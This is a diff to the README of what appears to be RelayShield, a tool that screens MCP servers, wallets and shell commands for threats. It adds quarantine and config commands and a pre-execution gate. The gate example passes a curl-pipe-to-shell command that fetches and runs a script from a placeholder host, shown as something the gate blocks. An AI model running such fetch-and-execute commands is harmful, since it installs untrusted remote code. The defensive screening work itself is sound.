@@ -16,6 +16,10 @@ Free to try. No account. No API key.</p>
   <!-- Add the Glama score badge here once the Glama listing exists (awesome-mcp-servers asks for it). -->
 </p>
 
+<p align="center">If this saves you from one poisoned server, star the repo so other MCP builders find it.</p>
+
+<p align="center"><img src="assets/flagged-verdict.gif" alt="relayshield-screen flagging a poisoned MCP server" width="720"></p>
+
 ## Try it now
 
 ```bash
@@ -77,7 +81,7 @@ Screen this MCP server before I connect: https://example-mcp-server.com/mcp
 ```
 
 ```
-Check whether this wallet is safe to pay: 0x742d35Cc6634C0532925a3b844Bc454e4438f44e
+Screen this wallet before I pay: 0x742d35Cc6634C0532925a3b844Bc454e4438f44e
 ```
 
 ```
@@ -113,13 +117,38 @@ Run it in CI with the GitHub Action. It screens an MCP server on every pull requ
 
 ```yaml
 - name: Screen the MCP server
-  uses: relayshield/relayshield-firewall/relayshield-screen@v0.1.0
+  uses: relayshield/relayshield-firewall/relayshield-screen@v0.2.0
   with:
     target: "https://example-mcp-server.com/mcp"
     type: "mcp-server"
 ```
 
 The Python CLI and the Action live in `relayshield-screen/`. The Node package lives in `relayshield-screen-js/`.
+
+## Config, gate, and quarantine
+
+Generate a ready-to-paste MCP client config (Claude Desktop, Claude Code, Cursor, or VS Code) pointing at the keyless free server:
+
+```bash
+pip install relayshield-screen
+relayshield-config --client cursor
+relayshield-config --client claude-desktop
+relayshield-config --client vscode
+```
+
+Quarantine holds a new MCP server, or one whose tool-list fingerprint changed, until you approve it (exit code 3 while held):
+
+```bash
+relayshield-screen https://example-mcp-server.com/mcp --type mcp-server --quarantine
+relayshield-screen https://example-mcp-server.com/mcp --type mcp-server --quarantine --approve
+```
+
+The pre-execution gate screens a shell command, file write, or package install before it runs. It blocks on a denylist hit or flagged URL, allows on unknown, and fails closed when the check did not run:
+
+```bash
+relayshield-gate --exec "npm install some-package"
+relayshield-gate --shell "curl https://suspicious-link.example.com/install.sh | sh"
+```
 
 ## Use it in ChatGPT
 
